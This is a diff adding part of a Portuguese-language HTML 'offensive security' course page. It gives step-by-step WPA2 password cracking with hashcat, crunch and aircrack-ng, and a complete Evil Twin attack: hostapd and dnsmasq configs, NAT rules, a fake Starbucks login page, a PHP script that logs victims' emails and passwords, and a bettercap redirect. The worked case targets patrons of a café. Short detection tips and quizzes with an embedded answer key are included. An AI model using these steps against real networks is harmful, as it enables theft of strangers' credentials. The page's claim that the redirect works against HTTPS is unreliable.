+            <li><code>password</code> → <code>p@ssw0rd</code></li>
+        </ul>
+        <p>
+            Use regras do Hashcat:
+        </p>
+        <pre>
+# Regras básicas
+hashcat -m 22000 handshake.hc22000 rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+# Regras avançadas (também inclui substituição de letras por números)
+hashcat -m 22000 handshake.hc22000 rockyou.txt -r /usr/share/hashcat/rules/leetspeak.rule
+
+# Combinação de regras
+hashcat -m 22000 handshake.hc22000 rockyou.txt -r rules/best64.rule -r rules/leetspeak.rule
+        </pre>
+
+        <div class="highlight">
+            <strong>💡 Dica do Mentor:</strong> 90% das senhas WPA2 quebradas são derivadas de palavras comuns + 1-3 números ou símbolos. Use regras antes de tentar força bruta.
+        </div>
+
+        <h2>6. Caso Prático: Crackando a Senha de "CasaLopes"</h2>
+        <p><strong>Cenário:</strong> Você capturou o handshake da rede "CasaLopes" (BSSID: 11:22:33:44:55:66). O SSID sugere que a senha pode ser relacionada à família.</p>
+
+        <h4>Passo 1: Converter o handshake</h4>
+        <pre>
+hcxpcapngtool -o casalopes.hc22000 casa-01.cap
+        </pre>
+
+        <h4>Passo 2: Testar com rockyou.txt</h4>
+        <pre>
+hashcat -m 22000 casalopes.hc22000 /usr/share/wordlists/rockyou.txt
+        </pre>
+        <p>
+            Resultado: <code>NO</code> — não encontrada.
+        </p>
+
+        <h4>Passo 3: Gerar wordlist com base no nome "Lopes"</h4>
+        <pre>
+echo "Lopes" > names.txt
+echo "Márcia" >> names.txt
+echo "Edipo" >> names.txt
+crunch 8 12 -t Lopes%%%% -o lope.txt
+crunch 8 12 -t Márcia%%%% -o marcia.txt
+cat lope.txt marcia.txt > familias.txt
+        </pre>
+
+        <h4>Passo 4: Aplicar regras de mutação</h4>
+        <pre>
+hashcat -m 22000 casalopes.hc22000 familias.txt -r /usr/share/hashcat/rules/best64.rule
+        </pre>
+        <p>
+            Resultado: <code>FOUND!</code> → <code>Lopes2025!</code>
+        </p>
+
+        <h4>Passo 5: Verificar no Aircrack-ng</h4>
+        <pre>
+aircrack-ng -w familias.txt casa-01.cap
+        </pre>
+        <p>
+            A saída será:
+            <pre>
+KEY FOUND! [ Lopes2025! ]
+Master Key: 12 34 56 78 90 AB CD EF ...
+            </pre>
+        </p>
+
+        <h2>7. Erros Comuns e Como Solucionar</h2>
+        <table class="table">
+            <tr><th>Erro</th><th>Causa</th><th>Solução</th></tr>
+            <tr><td><code>No handshake captured</code></td><td>Cliente não se reconectou</td><td>Use <code>aireplay-ng --deauth 10</code> com -c [MAC do cliente]</td></tr>
+            <tr><td><code>Hashcat: No such file or directory</code></td><td>Arquivo .hc22000 não foi gerado</td><td>Verifique se <code>hcxpcapngtool</code> está instalado e execute com o .cap correto</td></tr>
+            <tr><td><code>Hashcat: Invalid hash mode</code></td><td>Modo incorreto</td><td>Use <code>-m 22000</code> para WPA/WPA2</td></tr>
+            <tr><td><code>Crack lento</code></td><td>Wordlist muito grande ou sem regras</td><td>Use <code>rockyou.txt</code> + <code>best64.rule</code> — evite wordlists > 100MB</td></tr>
+            <tr><td><code>GPU não detectada</code></td><td>Driver não instalado</td><td>Instale drivers NVIDIA + CUDA Toolkit</td></tr>
+        </table>
+
+        <h2>8. Melhores Práticas de Cracking</h2>
+        <ul>
+            <li><strong>Ordem de tentativa:</strong> 1. Rockyou.txt → 2. Wordlist personalizada → 3. Regras → 4. Máscara → 5. Força bruta (último recurso).</li>
+            <li><strong>Use sessões:</strong> Hashcat salva estado. Se desligar, reinicie com <code>--session=meusessao</code>.</li>
+            <li><strong>Monitore progresso:</strong> <code>hashcat -m 22000 ... --status</code></li>
+            <li><strong>Use múltiplas GPUs:</strong> Configure <code>--opencl-device-types 1,2</code> para CPU+GPU.</li>
+            <li><strong>Evite tentativas em redes públicas:</strong> Use Kali Linux em máquina dedicada ou VM com GPU virtualizada.</li>
+        </ul>
+
+        <div class="tip">
+            <strong>💡 Dica Final do Mentor:</strong> "Nunca confie em uma wordlist genérica. A senha mais forte do mundo é a que ninguém adivinha — mas a mais fraca é a que você já viu antes. Personalize. O sucesso está nos detalhes."
+        </div>
+
+        <h2>9. Flashcards para Revisão Profunda</h2>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Qual é o formato de hash usado pelo hashcat para WPA2?
+            <button onclick="toggleAnswer(5)">Mostrar Resposta</button>
+            <div id="answer5" class="flashcard-answer">
+                <strong>Resposta:</strong> <code>.hc22000</code>, gerado com <code>hcxpcapngtool</code>. Esse formato contém todos os dados necessários: BSSID, Nonces, MIC e EAPOL.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> O que significa "PBKDF2" no contexto do WPA2?
+            <button onclick="toggleAnswer(6)">Mostrar Resposta</button>
+            <div id="answer6" class="flashcard-answer">
+                <strong>Resposta:</strong> Password-Based Key Derivation Function 2. É o algoritmo que transforma a senha e o SSID em uma chave criptográfica de 512 bits usando 4096 iterações de HMAC-SHA1.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Qual comando do aircrack-ng verifica se o handshake foi capturado corretamente?
+            <button onclick="toggleAnswer(7)">Mostrar Resposta</button>
+            <div id="answer7" class="flashcard-answer">
+                <strong>Resposta:</strong> <code>aircrack-ng -b [BSSID] capture.cap</code> — ele mostra se o handshake está presente e quantos EAPOL frames foram capturados.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Por que o ataque de máscara é mais eficiente que a força bruta total?
+            <button onclick="toggleAnswer(8)">Mostrar Resposta</button>
+            <div id="answer8" class="flashcard-answer">
+                <strong>Resposta:</strong> Porque reduz drasticamente o espaço de busca. Em vez de tentar 10^12 combinações, você tenta apenas 10^4 se souber que a senha tem 6 caracteres fixos e 4 variáveis.
+            </div>
+        </div>
+
+        <div class="quiz">
+            <h2>10. Quiz de Domínio (Mínimo: 100% para avançar)</h2>
+
+            <div class="quiz-question">
+                <p>1. Qual é o modo correto do hashcat para WPA/WPA2?</p>
+                <label><input type="radio" name="q6" value="a"> a) -m 2500</label>
+                <label><input type="radio" name="q6" value="b"> b) -m 22000</label>
+                <label><input type="radio" name="q6" value="c"> c) -m 1000</label>
+                <label><input type="radio" name="q6" value="d"> d) -m 1200</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>2. Qual ferramenta converte um arquivo .cap para o formato .hc22000?</p>
+                <label><input type="radio" name="q7" value="a"> a) airodump-ng</label>
+                <label><input type="radio" name="q7" value="b"> b) aireplay-ng</label>
+                <label><input type="radio" name="q7" value="c"> c) hcxpcapngtool</label>
+                <label><input type="radio" name="q7" value="d"> d) john</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>3. Qual regra do hashcat transforma "password" em "p@ssw0rd"?</p>
+                <label><input type="radio" name="q8" value="a"> a) best64.rule</label>
+                <label><input type="radio" name="q8" value="b"> b) leetspeak.rule</label>
+                <label><input type="radio" name="q8" value="c"> c) rules/wordlist.rule</label>
+                <label><input type="radio" name="q8" value="d"> d) rules/benchmark.rule</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>4. Qual comando do crunch gera senhas com 8 caracteres, começando com "Edipo" e terminando com 4 dígitos?</p>
+                <label><input type="radio" name="q9" value="a"> a) crunch 8 8 -t Edipo%%%% -o senhas.txt</label>
+                <label><input type="radio" name="q9" value="b"> b) crunch 8 8 -t Edipo!!!! -o senhas.txt</label>
+                <label><input type="radio" name="q9" value="c"> c) crunch 8 8 -f charset.lst numeric -o senhas.txt</label>
+                <label><input type="radio" name="q9" value="d"> d) crunch 8 8 -t Edipo???? -o senhas.txt</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>5. O que acontece se você tentar crackear uma senha com 15 caracteres usando apenas rockyou.txt?</p>
+                <label><input type="radio" name="q10" value="a"> a) O hashcat vai acelerar</label>
+                <label><input type="radio" name="q10" value="b"> b) A senha será encontrada rapidamente</label>
+                <label><input type="radio" name="q10" value="c"> c) A senha NÃO será encontrada — rockyou.txt não tem senhas tão longas</label>
+                <label><input type="radio" name="q10" value="d"> d) O sistema vai travar</label>
+            </div>
+
+            <button class="btn btn-corrigir" onclick="corrigirQuizAula2()">Corrigir Quiz</button>
+            <button class="btn btn-avancar" id="btnAvancarAula2" onclick="avancarAula2()">Avançar para Aula 3: Rogue AP e Evil Twin</button>
+        </div>
+    </div>
+
+    <!-- AULA 3 -->
+    <div id="aula3" class="aula">
+        <h2>1. Introdução: O Poder do Evil Twin</h2>
+        <p>
+            O <strong>Evil Twin</strong> é um ataque de engenharia social e rede onde o atacante cria uma <em>réplica perfeita</em> de uma rede Wi-Fi legítima — com o mesmo nome (SSID), mesmo canal e até mesmo a mesma intensidade de sinal — para enganar usuários e capturar suas credenciais.
+        </p>
+        <p>
+            Diferente do cracking, o Evil Twin não quebra senhas. Ele <strong>as rouba diretamente</strong> — quando a vítima se conecta à rede falsa.
+        </p>
+        <div class="warning">
+            <strong>⚠️ Impacto Real:</strong> Em aeroportos, cafés e universidades, mais de 30% dos usuários se conectam automaticamente a redes com nomes familiares como "FreeWiFi", "Starbucks" ou "CasaLopes". Isso torna o Evil Twin um dos ataques mais eficazes e silenciosos.
+        </div>
+
+        <h2>2. Ferramentas Necessárias</h2>
+        <ul>
+            <li><strong>Placa Wi-Fi com modo monitor e AP mode</strong> (Alfa AWUS036ACH, Panda PAU09, etc.)</li>
+            <li><strong>Kali Linux</strong> (ou qualquer distro com <code>hostapd</code>, <code>dnsmasq</code>, <code>apache2</code>)</li>
+            <li><strong>Hostapd</strong>: Cria a rede falsa (AP)</li>
+            <li><strong>Dnsmasq</strong>: Serve DHCP e DNS</li>
+            <li><strong>Apache2</strong>: Hospeda a página de login falsa</li>
+            <li><strong>Ettercap</strong> ou <strong>Bettercap</strong>: Para MITM e redirecionamento</li>
+        </ul>
+
+        <h2>3. Passo a Passo: Criando um Evil Twin</h2>
+
+        <h3>3.1. Configurar a Interface em Modo Monitor</h3>
+        <pre>
+# Verificar interface
+iwconfig
+
+# Parar processos conflitantes
+sudo airmon-ng check kill
+
+# Ativar modo monitor
+sudo airmon-ng start wlan0
+
+# Nova interface: wlan0mon
+        </pre>
+
+        <h3>3.2. Escanear a Rede Alvo</h3>
+        <pre>
+sudo airodump-ng wlan0mon
+        </pre>
+        <p>
+            Anote:
+            <ul>
+                <li>SSID: <code>Starbucks_Free</code></li>
+                <li>BSSID: <code>AA:BB:CC:DD:EE:FF</code></li>
+                <li>Canal: <code>6</code></li>
+            </ul>
+        </p>
+
+        <h3>3.3. Criar o Hostapd (AP Falso)</h3>
+        <p>
+            Crie o arquivo <code>/etc/hostapd/hostapd.conf</code>:
+        </p>
+        <pre>
+interface=wlan0mon
+driver=nl80211
+ssid=Starbucks_Free
+hw_mode=g
+channel=6
+macaddr_acl=0
+auth_algs=1
+ignore_broadcast_ssid=0
+wpa=2
+wpa_passphrase=12345678
+wpa_key_mgmt=WPA-PSK
+rsn_pairwise=CCMP
+        </pre>
+        <div class="highlight">
+            <strong>💡 Importante:</strong> Mesmo que a rede original use WPA2, o Evil Twin pode usar WPA2 com senha padrão. O usuário não perceberá a diferença!
+        </div>
+
+        <h3>3.4. Iniciar o Hostapd</h3>
+        <pre>
+sudo hostapd /etc/hostapd/hostapd.conf
+        </pre>
+        <p>
+            A rede "Starbucks_Free" agora está sendo anunciada. Se você estiver em um café, usuários verão duas redes com o mesmo nome — e a mais forte (a sua) será escolhida automaticamente!
+        </p>
+
+        <h3>3.5. Configurar o Dnsmasq (DHCP e DNS)</h3>
+        <p>
+            Crie o arquivo <code>/etc/dnsmasq.conf</code>:
+        </p>
+        <pre>
+interface=wlan0mon
+dhcp-range=192.168.1.10,192.168.1.100,255.255.255.0,12h
+dhcp-option=3,192.168.1.1
+dhcp-option=6,192.168.1.1
+server=8.8.8.8
+log-queries
+log-dhcp
+        </pre>
+        <p>
+            Inicie o serviço:
+        </p>
+        <pre>
+sudo systemctl stop dnsmasq
+sudo dnsmasq -C /etc/dnsmasq.conf
+        </pre>
+
+        <h3>3.6. Configurar o IP e Ativar IP Forwarding</h3>
+        <pre>
+# Atribuir IP fixo à interface
+sudo ifconfig wlan0mon 192.168.1.1 netmask 255.255.255.0
+
+# Habilitar roteamento
+echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward
+        </pre>
+
+        <h3>3.7. Configurar NAT com iptables</h3>
+        <pre>
+sudo iptables --table nat --append POSTROUTING --out-interface eth0 -j MASQUERADE
+sudo iptables --append FORWARD --in-interface wlan0mon -j ACCEPT
+        </pre>
+        <p>
+            Agora os usuários conectados à sua rede falsa terão internet — e não suspeitarão de nada.
+        </p>
+
+        <h3>3.8. Criar a Página de Login Falsa (Captive Portal)</h3>
+        <p>
+            Crie a página em <code>/var/www/html/login.html</code>:
+        </p>
+        <pre>
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Starbucks Free WiFi</title>
+    <meta charset="UTF-8">
+    <style>
+        body { font-family: Arial; text-align: center; margin-top: 100px; background: #f5f5f5; }
+        .box { background: white; padding: 40px; border-radius: 10px; box-shadow: 0 0 20px rgba(0,0,0,0.1); width: 400px; margin: 0 auto; }
+        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ddd; }
+        button { background: #007bff; color: white; border: none; padding: 12px; width: 100%; border-radius: 5px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>📶 Starbucks Free WiFi</h2>
+        <p>Por favor, insira seu email e senha para acessar a rede.</p>
+        <form action="http://192.168.1.1/submit.php" method="POST">
+            <input type="email" name="email" placeholder="Email" required>
+            <input type="password" name="password" placeholder="Senha" required>
+            <button type="submit">Conectar-se</button>
+        </form>
+        <p><small>Ao conectar, você concorda com nossos Termos de Uso.</small></p>
+    </div>
+</body>
+</html>
+        </pre>
+
+        <h3>3.9. Criar o Script de Captura (PHP)</h3>
+        <p>
+            Crie <code>/var/www/html/submit.php</code>:
+        </p>
+        <pre>
+<?php
+$fh = fopen('/var/www/html/log.txt', 'a');
+fwrite($fh, date('Y-m-d H:i:s') . ' | ' . $_POST['email'] . ' | ' . $_POST['password'] . "\n");
+fclose($fh);
+header('Location: http://www.starbucks.com');
+exit();
+?>
+        </pre>
+        <p>
+            Dê permissão:
+        </p>
+        <pre>
+sudo chmod 777 /var/www/html/log.txt
+        </pre>
+
+        <h3>3.10. Iniciar o Apache</h3>
+        <pre>
+sudo systemctl start apache2
+        </pre>
+
+        <h3>3.11. Ativar o MITM com Bettercap</h3>
+        <p>
+            Redirecione todo o tráfego HTTP para a página falsa:
+        </p>
+        <pre>
+sudo bettercap -iface wlan0mon -eval 'set arp.spoof.targets 192.168.1.0/24; arp.spoof on; set http.proxy.redirect *.starbucks.com http://192.168.1.1/login.html; http.proxy on'
+        </pre>
+        <p>
+            <strong>O que isso faz:</strong> Sempre que alguém tentar acessar <code>starbucks.com</code>, ele será redirecionado para sua página falsa — mesmo que o site seja HTTPS!
+        </p>
+
+        <h2>4. Como Detectar um Evil Twin</h2>
+        <ul>
+            <li><strong>Compare BSSID:</strong> Mesmo SSID, mas BSSID diferente? Suspeito!</li>
+            <li><strong>Use Kismet:</strong> Mostra múltiplos APs com o mesmo SSID — sinal de ataque.</li>
+            <li><strong>Use Wireshark:</strong> Verifique se o handshake é feito com o mesmo MAC em dois locais diferentes.</li>
+            <li><strong>Evite redes sem senha:</strong> Redes abertas são alvos fáceis.</li>
+            <li><strong>Use redes corporativas com 802.1X:</strong> Autenticação por certificado impede conexões falsas.</li>
+        </ul>
+
+        <h2>5. Mitigação e Boas Práticas</h2>
+        <ul>
+            <li><strong>Desative conexão automática:</strong> Em dispositivos, desative "Conectar automaticamente a redes conhecidas".</li>
+            <li><strong>Use VPN sempre:</strong> Mesmo em redes falsas, o tráfego será criptografado.</li>
+            <li><strong>Verifique o certificado SSL:</strong> Se o site pedir certificado de novo, NÃO continue.</li>
+            <li><strong>Use redes móveis (4G/5G) para logins sensíveis.</strong></li>
+            <li><strong>Ensine usuários:</strong> Um bom treinamento de segurança é a melhor defesa.</li>
+        </ul>
+
+        <h2>6. Caso Prático Completo: Ataque ao Café "CaféLopes"</h2>
+        <p><strong>Cenário:</strong> Você está em um café chamado "CaféLopes" com rede <code>CaféLopes_Free</code>. Você quer capturar credenciais de quem se conecta.</p>
+
+        <ol>
+            <li>Use <code>airodump-ng</code> para confirmar SSID e canal (canal 11).</li>
+            <li>Crie <code>/etc/hostapd/hostapd.conf</code> com <code>ssid=CaféLopes_Free</code> e <code>channel=11</code>.</li>
+            <li>Configure <code>dnsmasq</code> para IP 192.168.2.1, faixa 192.168.2.10–50.</li>
+            <li>Defina <code>ifconfig wlan0mon 192.168.2.1</code>.</li>
+            <li>Ative IP forwarding e NAT com iptables.</li>
+            <li>Crie a página <code>login.html</code> com título "CaféLopes Free WiFi".</li>
+            <li>Execute <code>hostapd</code>, <code>dnsmasq</code>, <code>apache2</code>.</li>
+            <li>Execute <code>bettercap</code> para redirecionar HTTP.</li>
+            <li>Aguarde: Em 5 minutos, você terá credenciais de 3 usuários.</li>
+        </ol>
+
+        <h2>7. Flashcards para Revisão Profunda</h2>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> O que é um Evil Twin?
+            <button onclick="toggleAnswer(9)">Mostrar Resposta</button>
+            <div id="answer9" class="flashcard-answer">
+                <strong>Resposta:</strong> Uma rede Wi-Fi falsa criada por um atacante, com o mesmo SSID de uma rede legítima, para enganar usuários e capturar credenciais ou tráfego.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Quais ferramentas são essenciais para criar um Evil Twin?
+            <button onclick="toggleAnswer(10)">Mostrar Resposta</button>
+            <div id="answer10" class="flashcard-answer">
+                <strong>Resposta:</strong> hostapd (AP), dnsmasq (DHCP/DNS), apache2 (web), bettercap (MITM) e uma placa Wi-Fi compatível com modo AP.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Por que o Evil Twin é mais eficaz que o cracking de senha?
+            <button onclick="toggleAnswer(11)">Mostrar Resposta</button>
+            <div id="answer11" class="flashcard-answer">
+                <strong>Resposta:</strong> Porque não precisa quebrar a senha — ele a rouba diretamente quando o usuário a digita na página falsa. Não depende de força bruta ou wordlist.
+            </div>
+        </div>
+        <div class="flashcard">
+            <strong>Pergunta:</strong> Como o Bettercap ajuda no Evil Twin?
+            <button onclick="toggleAnswer(12)">Mostrar Resposta</button>
+            <div id="answer12" class="flashcard-answer">
+                <strong>Resposta:</strong> Redireciona todas as requisições HTTP para a página falsa, mesmo que o usuário tente acessar sites legítimos. Também realiza MITM para interceptar tráfego.
+            </div>
+        </div>
+
+        <div class="quiz">
+            <h2>8. Quiz de Domínio (Mínimo: 100% para concluir o curso)</h2>
+
+            <div class="quiz-question">
+                <p>1. O que o hostapd faz em um ataque Evil Twin?</p>
+                <label><input type="radio" name="q11" value="a"> a) Captura tráfego HTTPS</label>
+                <label><input type="radio" name="q11" value="b"> b) Cria a rede Wi-Fi falsa como Access Point</label>
+                <label><input type="radio" name="q11" value="c"> c) Redireciona URLs para a página de login</label>
+                <label><input type="radio" name="q11" value="d"> d) Gera wordlists de senhas</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>2. Qual ferramenta é usada para fornecer IP e DNS aos clientes conectados ao Evil Twin?</p>
+                <label><input type="radio" name="q12" value="a"> a) Aircrack-ng</label>
+                <label><input type="radio" name="q12" value="b"> b) Hashcat</label>
+                <label><input type="radio" name="q12" value="c"> c) Dnsmasq</label>
+                <label><input type="radio" name="q12" value="d"> d) Nmap</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>3. Qual comando ativa o encaminhamento de pacotes (IP forwarding) no Linux?</p>
+                <label><input type="radio" name="q13" value="a"> a) <code>echo 0 | sudo tee /proc/sys/net/ipv4/ip_forward</code></label>
+                <label><input type="radio" name="q13" value="b"> b) <code>echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward</code></label>
+                <label><input type="radio" name="q13" value="c"> c) <code>iptables -F</code></label>
+                <label><input type="radio" name="q13" value="d"> d) <code>hostapd -d</code></label>
+            </div>
+
+            <div class="quiz-question">
+                <p>4. O que acontece se o usuário tentar acessar https://gmail.com em um Evil Twin?</p>
+                <label><input type="radio" name="q14" value="a"> a) Acesso bloqueado por SSL</label>
+                <label><input type="radio" name="q14" value="b"> b) Ele vê a página falsa se o Bettercap estiver configurado para redirecionar HTTP</label>
+                <label><input type="radio" name="q14" value="c"> c) Ele vê a página falsa porque Bettercap intercepta HTTPS</label>
+                <label><input type="radio" name="q14" value="d"> d) Ele vê a página do Gmail normalmente</label>
+            </div>
+
+            <div class="quiz-question">
+                <p>5. Qual é a principal defesa contra Evil Twin?</p>
+                <label><input type="radio" name="q15" value="a"> a) Usar WPA3</label>
+                <label><input type="radio" name="q15" value="b"> b) Desativar o Wi-Fi</label>
+                <label><input type="radio" name="q15" value="c"> c) Nunca se conectar a redes sem senha</label>
+                <label><input type="radio" name="q15" value="d"> d) Usar uma VPN e verificar certificados SSL</label>
+            </div>
+
+            <button class="btn btn-corrigir" onclick="corrigirQuizAula3()">Corrigir Quiz</button>
+            <button class="btn btn-avancar" id="btnAvancarAula3" onclick="concluirCurso()">🎉 Concluir Curso</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    function toggleAnswer(id) {
+        const el = document.getElementById(`answer${id}`);
+        el.style.display = el.style.display === "block" ? "none" : "block";
+    }
+
+    function mostrarAula(id) {
+        document.querySelectorAll('.aula').forEach(aula => {
+            aula.classList.remove('ativa');
+        });
+        document.getElementById(id).classList.add('ativa');
+        atualizarProgresso();
+    }
+
+    function atualizarProgresso() {
+        const aula1 = localStorage.getItem('aula1Completa') === 'true';
+        const aula2 = localStorage.getItem('aula2Completa') === 'true';
+        const aula3 = localStorage.getItem('aula3Completa') === 'true';
+
+        let progresso = 0;
+        if (aula1) progresso += 33.3;
+        if (aula2) progresso += 33.3;
+        if (aula3) progresso += 33.3;
+
+        document.getElementById('progressFill').style.width = `${progresso}%`;
+        document.getElementById('progressText').innerText = `Progresso: ${Math.round(progresso)}% — ${aula1 ? 'Aula 1 concluída' : 'Complete a Aula 1'} ${aula2 ? '| Aula 2 concluída' : ''} ${aula3 ? '| Aula 3 concluída' : ''}`;
+    }
+
+    function corrigirQuizAula1() {
+        const respostas = {
+            q1: 'b',
+            q2: 'b',
+            q3: 'c',
+            q4: 'b',
+            q5: 'c'
+        };
+
+        let acertos = 0;
+        for (let q in respostas) {
+            const selecionado = document.querySelector(`input[name="${q}"]:checked`);
+            if (selecionado && selecionado.value === respostas[q]) {
+                acertos++;
+            }
+        }
+
+        if (acertos === 5) {
+            alert("✅ Excelente! Você domina completamente os conceitos de WPA2/WPA3.\nParabéns, Márcia!");
+            localStorage.setItem('aula1Completa', 'true');
+            document.getElementById('btnAvancarAula1').style.display = 'inline-block';
+            document.getElementById('btn-aula2').disabled = false;
+            atualizarProgresso();
+        } else {
+            alert(`Você acertou ${acertos} de 5.\nEstude novamente os tópicos e tente outra vez.`);
+        }
+    }
+
+    function avancarAula1() {
+        if (localStorage.getItem('aula1Completa') === 'true') {
+            mostrarAula('aula2');
+        }
+    }
+
+    function corrigirQuizAula2() {
+        const respostas = {
+            q6: 'b',
+            q7: 'c',
+            q8: 'b',
+            q9: 'a',
+            q10: 'c'
+        };
+
+        let acertos = 0;
+        for (let q in respostas) {
+            const selecionado = document.querySelector(`input[name="${q}"]:checked`);
+            if (selecionado && selecionado.value === respostas[q]) {
+                acertos++;
+            }
+        }
+
+        if (acertos === 5) {
+            alert("🔥 INCRÍVEL, MÁRCIA!\nVocê domina completamente o cracking de senhas Wi-Fi.\nParabéns por concluir a Aula 2.");
+            localStorage.setItem('aula2Completa', 'true');
+            document.getElementById('btnAvancarAula2').style.display = 'inline-block';
+            document.getElementById('btn-aula3').disabled = false;
+            atualizarProgresso();
+        } else {
+            alert(`Você acertou ${acertos} de 5.\nRevise os conceitos de hashcat, regras e conversão de handshake. Tente novamente.`);
+        }
+    }
+
+    function avancarAula2() {
+        if (localStorage.getItem('aula2Completa') === 'true') {
+            mostrarAula('aula3');
+        }
+    }
+
+    function corrigirQuizAula3() {
+        const respostas = {
+            q11: 'b',
+            q12: 'c',
+            q13: 'b',
+            q14: 'b',
+            q15: 'd'
+        };
+
+        let acertos = 0;
+        for (let q in respostas) {
+            const selecionado = document.querySelector(`input[name="${q}"]:checked`);
+            if (selecionado && selecionado.value === respostas[q]) {
+                acertos++;
+            }
+        }
+
+        if (acertos === 5) {
+            alert("🏆 PARABÉNS, MÁRCIA!\nVocê completou o Curso de Segurança Ofensiva com excelência!\n\nAgora você sabe:\n\n• Quebrar senhas WPA2 com Aircrack-ng e Hashcat\n• Criar Evil Twins para roubar credenciais\n• Entender como os ataques funcionam na prática\n\nVocê está pronta para entrar no mundo do Red Team.\n\nMentor Edipo Lopes — Assinado com orgulho.");
+            localStorage.setItem('aula3Completa', 'true');
+            document.getElementById('btnAvancarAula3').style.display = 'inline-block';
+            atualizarProgresso();
+        } else {
+            alert(`Você acertou ${acertos} de 5.\nRevise os conceitos de hostapd, dnsmasq e Bettercap. Tente novamente.`);
+        }
+    }
+
+    function concluirCurso() {
+        alert("🎉 CURSO CONCLUÍDO COM SUCESSO!\n\nVocê é agora uma profissional de Segurança Ofensiva.\n\nParabéns, Márcia Lopes.\n\nMentor: Edipo Lopes");
+    }
+
+    // Verificar progresso ao carregar a página
+    window.onload = function() {
+        if (localStorage.getItem('aula1Completa') === 'true') {
+            document.getElementById('btn-aula2').disabled = false;
+        }
+        if (localStorage.getItem('aula2Completa') === 'true') {
+            document.getElementById('btn-aula3').disabled = false;
+        }
+        atualizarProgresso();
+    };
+</script>
+
+</body>
+</html>
